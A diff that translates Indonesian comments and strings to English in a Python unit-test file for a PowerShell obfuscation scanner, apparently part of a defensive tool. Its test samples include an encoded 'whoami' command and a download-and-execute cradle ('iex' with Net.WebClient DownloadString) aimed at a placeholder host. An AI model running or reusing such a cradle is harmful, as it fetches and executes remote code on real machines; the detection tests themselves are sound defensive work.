@@ -1,7 +1,7 @@
-"""Zero network — test ps_obf_scan (pemindai penanda obfuscation PowerShell).
+"""Zero network — test ps_obf_scan (PowerShell obfuscation marker scanner).
 
-Semua sampel = string statis di memori; tool tidak pernah mengeksekusi
-skrip dan test tidak menyentuh jaringan.
+Every sample = a static in-memory string; the tool never executes
+scripts and the tests do not touch the network.
 """
 from __future__ import annotations
 
@@ -29,19 +29,19 @@ def checks(fnds):
 
 CLEAN = """param($Name)
 Get-Process -Name $Name | Select-Object -First 5
-Write-Output "selesai"
+Write-Output "done"
 """
 
 
 class TestScanText(unittest.TestCase):
-    """Zero network — taksonomi penanda pada string."""
+    """Zero network — marker taxonomy on strings."""
 
     def test_clean_without_marker(self):
         fnds, dec = ps.scan_text(CLEAN)
         self.assertEqual(fnds, [])
         self.assertEqual(dec, [])
 
-    def test_encoded_command_terdekode(self):
+    def test_encoded_command_decoded(self):
         payload = enc_cmd("Get-Service; whoami")
         fnds, dec = ps.scan_text(f"powershell -EncodedCommand {payload}")
         self.assertIn("encoded-command", checks(fnds))
@@ -58,9 +58,9 @@ class TestScanText(unittest.TestCase):
         self.assertIn("[.]", dec[0]["decoded"])
 
     def test_broken_encoded_command_still_found(self):
-        # payload cukup panjang tapi hasil dekodenya bukan teks plausibel:
-        # temuan tetap ada, dekode gagal tercatat eksplisit (bukan crash,
-        # bukan "bersih")
+        # the payload is long enough but its decoded form is not plausible text:
+        # the finding stays, the failed decode is recorded explicitly (not a crash,
+        # not "clean")
         fnds, dec = ps.scan_text(f"powershell -enc {'x' * 40}")
         self.assertIn("encoded-command", checks(fnds))
         self.assertEqual(len(dec), 1)
@@ -70,7 +70,7 @@ class TestScanText(unittest.TestCase):
     def test_iex_and_cradle(self):
         fnds, _ = ps.scan_text(
             "iex (New-Object Net.WebClient).DownloadString("
-            "'http://x.example/x')")  # noqa: S113 — sampel statis, tidak diakses
+            "'http://x.example/x')")  # noqa: S113 — static sample, not accessed
         self.assertIn("iex-variant", checks(fnds))
         self.assertIn("web-cradle", checks(fnds))
         self.assertEqual(
@@ -109,7 +109,7 @@ class TestScanText(unittest.TestCase):
 
 
 class TestFilesAndCLI(unittest.TestCase):
-    """Zero network — pemindaian file + exit code."""
+    """Zero network — file scanning + exit codes."""
 
     def test_binary_file_fail_closed(self):
         with tempfile.NamedTemporaryFile(suffix=".ps1", delete=False) as fh:
@@ -149,7 +149,7 @@ class TestFilesAndCLI(unittest.TestCase):
 
             r2 = subprocess.run(
                 [sys.executable, str(ROOT / "tools" / "ps_obf_scan.py"),
-                 "--file", str(Path(td) / "tak-ada.ps1")],
+                 "--file", str(Path(td) / "missing.ps1")],
                 capture_output=True, text=True, timeout=60)
             self.assertEqual(r2.returncode, 2)
 
@@ -166,7 +166,7 @@ class TestFilesAndCLI(unittest.TestCase):
                 [sys.executable, str(ROOT / "tools" / "ps_obf_scan.py"),
                  "--file", str(f)],
                 capture_output=True, text=True, timeout=60)
-            self.assertEqual(rh.returncode, 0)  # high gate: medium lolos
+            self.assertEqual(rh.returncode, 0)  # high gate: medium passes
 
     def test_empty_dir_exit_2(self):
         with tempfile.TemporaryDirectory() as td:
